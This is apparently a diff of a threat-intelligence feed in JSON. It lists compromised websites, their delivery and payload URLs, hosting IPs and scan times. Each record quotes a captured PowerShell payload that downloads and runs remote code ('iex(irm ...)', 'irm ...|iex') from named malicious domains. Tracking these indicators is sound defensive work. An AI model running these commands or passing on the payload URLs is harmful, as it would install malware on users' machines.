@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "www.daztech-intl.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "72.167.204.24"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxkjtmiv07c70omlzt30433v",
+    "ScannedAt": "2026-12-12T15:07:25.458000+00:00"
+  },
+  {
     "UrlDomain": "www.jscsecurity.com.my",
     "DeliveryUrl": [
       "ballardinteractive.com"
@@ -12087,199 +12113,5 @@
     ],
     "ReportId": "cmx6bdjf70bi80omldzeyy6yo",
     "ScannedAt": "2026-12-02T16:02:11.534000+00:00"
-  },
-  {
-    "UrlDomain": "alexiayourpalmbeachrealtor.com",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "132.148.217.151"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx6a80qj0be40omluvbnozja",
-    "ScannedAt": "2026-12-02T15:29:54.409000+00:00"
-  },
-  {
-    "UrlDomain": "whitedoorstudio.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "IP": [
-      "95.142.78.113"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/d09ec5f7a0c07923'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d09ec5f7a0c07923"
-    ],
-    "ReportId": "cmx69bmwg0b1n0omlgc5bu5ue",
-    "ScannedAt": "2026-12-02T15:04:43.504000+00:00"
-  },
-  {
-    "UrlDomain": "fifthrock.in",
-    "DeliveryUrl": [
-      "hotelcapodistella-elba.com"
-    ],
-    "PayloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "IP": [
-      "92.249.46.81"
-    ],
-    "Related": [
-      {
-        "Value": "ocaoaooaevcian.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
-    "ResolvedDownloadUrl": [
-      "https://hotelcapodistella-elba.com/KpV",
-      "https://ocaoaooaevcian.com/h"
-    ],
-    "ReportId": "cmx699vbc0ay90oml3g7qsnck",
-    "ScannedAt": "2026-12-02T15:03:21.081000+00:00"
-  },
-  {
-    "UrlDomain": "stagingatria.dreamhosters.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "IP": [
-      "66.33.207.14"
-    ],
-    "Related": [
-      {
-        "Value": "https://browse-gh-codes.beer/api.php?s=7f6210a091c37ae9bfa1bfd2562d440d842370e171427c6b&amp;_v=29937060",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/b8a71de1879f252b'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/b8a71de1879f252b"
-    ],
-    "ReportId": "cmx696cys0awx0omlmpsn6em7",
-    "ScannedAt": "2026-12-02T15:00:37.333000+00:00"
-  },
-  {
-    "UrlDomain": "riverdogsblues.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer",
-      "base.gateway.tenderly.co"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "IP": [
-      "162.215.248.203"
-    ],
-    "Related": [
-      {
-        "Value": "https://base.gateway.tenderly.co",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'browse-gh-codes.beer/4f8fe70655057b65'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/4f8fe70655057b65"
-    ],
-    "ReportId": "cmx696byt0awm0omlf5vmiwhz",
-    "ScannedAt": "2026-12-02T15:00:36.010000+00:00"
-  },
-  {
-    "UrlDomain": "hahn-eng.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "158.106.144.74"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695qgo0av40oml46600ztk",
-    "ScannedAt": "2026-12-02T15:00:08.178000+00:00"
-  },
-  {
-    "UrlDomain": "www.cybernet.co.tz",
-    "DeliveryUrl": [],
-    "PayloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "IP": [
-      "41.222.56.187"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/mintrocket36/458c-890c-4e8d57d2de22/-/raw/main/9119-4c70-a883-a628272a8917"
-    ],
-    "ReportId": "cmx695m350aua0oml6iia04hf",
-    "ScannedAt": "2026-12-02T15:00:02.522000+00:00"
-  },
-  {
-    "UrlDomain": "www.yvmovepaddle.com",
-    "DeliveryUrl": [
-      "browse-gh-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "IP": [
-      "100.24.213.253"
-    ],
-    "Related": [],
-    "Payload": "irm 'browse-gh-codes.beer/d5cb55f30c0592e6'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://browse-gh-codes.beer/d5cb55f30c0592e6"
-    ],
-    "ReportId": "cmx695fsj0ats0oml527ogzff",
-    "ScannedAt": "2026-12-02T14:59:54.342000+00:00"
   }
 ]
